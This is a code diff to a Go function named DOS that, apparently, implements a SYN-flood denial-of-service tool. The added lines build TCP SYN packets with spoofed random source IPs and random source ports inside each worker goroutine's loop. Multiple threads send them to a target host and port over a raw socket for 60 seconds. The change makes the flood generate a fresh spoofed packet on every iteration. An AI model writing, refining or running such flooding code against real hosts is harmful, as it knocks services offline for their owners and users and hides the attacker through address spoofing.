@@ -21,21 +21,6 @@ func DOS(target string, port int, threads int) {
 	// run for 60 seconds
 	ticker := time.NewTicker(time.Duration(60) * time.Second)
 
-	// create raw packet
-
-	ip := &layers.IPv4{
-		SrcIP: net.ParseIP(generateRandomIP()),
-		DstIP: targetip[0],
-	}
-
-	buf := gopacket.NewSerializeBuffer()
-	opts := gopacket.SerializeOptions{} // See SerializeOptions for more details.
-	err := ip.SerializeTo(buf, opts)
-	if err != nil {
-		fmt.Println(err)
-		os.Exit(1)
-	}
-
 	for i := 0; i < threads; i++ {
 		wg.Add(1)
 		go func() {
@@ -45,6 +30,34 @@ func DOS(target string, port int, threads int) {
 				case <-ticker.C:
 					return
 				default:
+					// create raw packet
+
+					buf := gopacket.NewSerializeBuffer()
+					opts := gopacket.SerializeOptions{
+						FixLengths:       true,
+						ComputeChecksums: true,
+					}
+					gopacket.SerializeLayers(buf, opts,
+						&layers.Ethernet{},
+						&layers.IPv4{
+							SrcIP: net.ParseIP(generateRandomIP()),
+							DstIP: targetip[0],
+						},
+						&layers.TCP{
+							SrcPort: layers.TCPPort(rand.Intn(65535)),
+							DstPort: layers.TCPPort(port),
+							SYN:     true,
+							FIN:     false,
+							ACK:     false,
+							RST:     false,
+							URG:     false,
+							ECE:     false,
+							CWR:     false,
+							NS:      false,
+							Seq:     0,
+							Window:  65535,
+						},
+						gopacket.Payload([]byte{1, 2, 3, 4}))
 					// create raw socket
 					conn, err := net.Dial("ip4:tcp", target)
 					if err != nil {
@@ -58,6 +71,7 @@ func DOS(target string, port int, threads int) {
 						fmt.Println(err)
 						os.Exit(1)
 					}
+
 				}
 			}
 		}()
